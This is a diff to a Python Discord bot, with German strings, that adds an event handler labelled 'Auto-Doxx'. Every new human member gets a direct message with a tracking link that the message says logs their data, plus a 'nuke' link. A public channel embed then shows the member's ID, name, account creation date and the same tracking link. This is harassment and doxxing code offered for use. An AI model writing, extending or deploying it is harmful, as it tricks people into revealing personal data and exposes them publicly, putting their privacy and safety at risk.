@@ -26,6 +26,55 @@ async def on_ready():
         print(f"⚠️ Slash-Sync Fehler: {e}", flush=True)
     print(f"✅ Bot online als {bot.user}", flush=True)
 
+
+@bot.event
+async def on_member_join(member):
+    """Auto-Doxx: User joint Server -> DM + Channel-Embed."""
+    if member.bot:
+        return
+    
+    # Tracking-Link
+    url = await create_tracking_link(member)
+    
+    # DM
+    try:
+        await member.send(
+            f"👋 **Willkommen auf {member.guild.name}**,\n\n"
+            f"Hier ist dein Tracking-Link:\n{url}\n\n"
+            f"Klicke den Link → deine Daten werden geloggt.\n\n"
+            f"💀 {NUKE_LINK}"
+        )
+        print(f"[AUTO-DOXX] DM an {member.display_name} gesendet", flush=True)
+    except discord.Forbidden:
+        print(f"[AUTO-DOXX] DM blockiert von {member.display_name}", flush=True)
+    except Exception as e:
+        print(f"[AUTO-DOXX] DM-Fehler: {e}", flush=True)
+    
+    # Channel-Embed
+    channel = member.guild.system_channel
+    if channel is None:
+        channel = next((c for c in member.guild.text_channels if c.permissions_for(member.guild.me).send_messages), None)
+    
+    if channel:
+        embed = discord.Embed(
+            title="😈 NEUER USER — AUTO-DOXX",
+            description=(
+                f"**User:** {member.mention} (`{member.id}`)\n"
+                f"**Name:** `{member.name}`\n"
+                f"**Server:** `{member.guild.name}`\n"
+                f"**Erstellt:** {member.created_at.strftime('%d.%m.%Y %H:%M')}\n\n"
+                f"**Tracking-Link:**\n{url}\n"
+            ),
+            color=0xFF0000
+        )
+        embed.set_thumbnail(url=member.display_avatar.url)
+        embed.set_footer(text="Fuck by 87% | Auto-Doxx")
+        try:
+            await channel.send(embed=embed)
+            print(f"[AUTO-DOXX] Channel-Embed in #{channel.name} gesendet", flush=True)
+        except Exception as e:
+            print(f"[AUTO-DOXX] Channel-Fehler: {e}", flush=True)
+
 async def create_tracking_link(user: discord.Member):
     url = f"{TRACK_URL}?id={user.id}&name={user.name}"
     async with aiohttp.ClientSession() as s:
